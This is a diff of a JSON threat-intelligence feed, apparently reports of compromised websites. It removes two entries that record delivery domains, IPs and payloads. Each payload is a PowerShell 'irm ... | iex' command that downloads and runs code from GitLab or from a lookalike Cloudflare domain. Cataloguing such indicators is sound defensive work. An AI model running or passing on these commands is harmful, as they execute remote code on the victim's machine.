@@ -5838,56 +5838,5 @@
     ],
     "ReportId": "cmxjkybzg06l90omlgufg6y5h",
     "ScannedAt": "2026-12-11T22:51:18.530000+00:00"
-  },
-  {
-    "UrlDomain": "ninjacart.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/dryion515/d837-7a1b-4e39-8944-9dd2ba91e1bd/-/raw/main/e4ac-5c3d-409c-8341-3b8d72961932"
-    ],
-    "IP": [
-      "13.233.227.107"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/dryion515/d837-7a1b-4e39-8944-9dd2ba91e1bd/-/raw/main/e4ac-5c3d-409c-8341-3b8d72961932 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/dryion515/d837-7a1b-4e39-8944-9dd2ba91e1bd/-/raw/main/e4ac-5c3d-409c-8341-3b8d72961932"
-    ],
-    "ReportId": "cmxjdu4iw05x80omliivk9zpa",
-    "ScannedAt": "2026-12-11T19:32:04.801000+00:00"
-  },
-  {
-    "UrlDomain": "elevage-sphynx.com",
-    "DeliveryUrl": [
-      "cloflare-codes.beer",
-      "framesavecloudjs.beer"
-    ],
-    "PayloadUrl": [
-      "https://cloflare-codes.beer/ca3753ea7dd05787"
-    ],
-    "IP": [
-      "46.105.204.27"
-    ],
-    "Related": [
-      {
-        "Value": "https://cloflare-codes.beer/api.php?s=cded6d4bef1249a14555fae38c6609d0afe550847658a7b2",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://cloflare-codes.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'cloflare-codes.beer/ca3753ea7dd05787'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://cloflare-codes.beer/ca3753ea7dd05787"
-    ],
-    "ReportId": "cmxjdsy7h05wg0omlh1n8rv29",
-    "ScannedAt": "2026-12-11T19:31:10.052000+00:00"
   }
 ]
